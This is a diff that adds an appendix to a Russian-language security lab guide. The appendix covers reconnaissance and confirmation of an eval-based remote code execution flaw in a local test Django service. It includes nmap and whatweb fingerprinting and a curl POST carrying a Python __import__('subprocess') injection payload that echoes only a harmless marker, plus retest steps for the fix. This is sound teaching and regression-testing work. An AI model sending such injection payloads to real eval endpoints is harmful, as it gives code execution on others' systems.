@@ -175,3 +175,25 @@ docker compose exec web python manage.py check
 ```
 
 Затем повторите HTTP-запрос A.2 на исправленном deployment: маркер не должен появиться, ожидается контролируемый отказ. manage.py check проверяет конфигурацию, но не заменяет отдельный patched regression test. Такой тест должен проверять отсутствие marker для A.2 и сохранение разрешённой арифметики.
+
+
+## Приложение B. CLI-разведка обработчика и безопасное подтверждение eval
+
+```bash
+export LAB_HOST='127.0.0.1'
+export LAB_BASE="http://$LAB_HOST:8001"
+nmap -n -Pn -sT -sV -p 8001 "$LAB_HOST"
+whatweb -a 1 "$LAB_BASE/"
+curl -sS "$LAB_BASE/" -o lab05-index.html
+grep -Ein '<form|method=.post|textarea|input|expression|evaluate' lab05-index.html
+curl -sS -i -b reader.cookies -X POST \
+  --data-urlencode 'expression=1+1' \
+  "$LAB_BASE/_lab/rce/evaluate/"
+curl -sS -i -b reader.cookies -X POST \
+  --data-urlencode "expression=__import__('subprocess').run(['printf','LAB-RCE-CLI-MARKER'],capture_output=True,text=True).stdout" \
+  "$LAB_BASE/_lab/rce/evaluate/"
+```
+
+Nmap/WhatWeb выполняют ограниченный fingerprint. `grep` ищет формы и возможные поля на главной странице; фактический workflow и POST-параметр подтвердите через DevTools → Network, не отправляйте payload произвольным URL. Первый POST — арифметический baseline. Второй передаёт единственный безвредный marker через Python expression; `--data-urlencode` кодирует кавычки и скобки. Для уязвимого fixture ожидается HTTP 200 с `LAB-RCE-CLI-MARKER` внутри JSON result.
+
+Это подтверждает выполнение выражения в тестовом процессе, но не разрешает чтение файлов, переменных окружения, сетевые действия, persistence или выход из контейнера. Сохраните request/response без cookie. Retest: произвольное выражение с вызовом Python API отклоняется, marker отсутствует, штатная операция сохраняется.
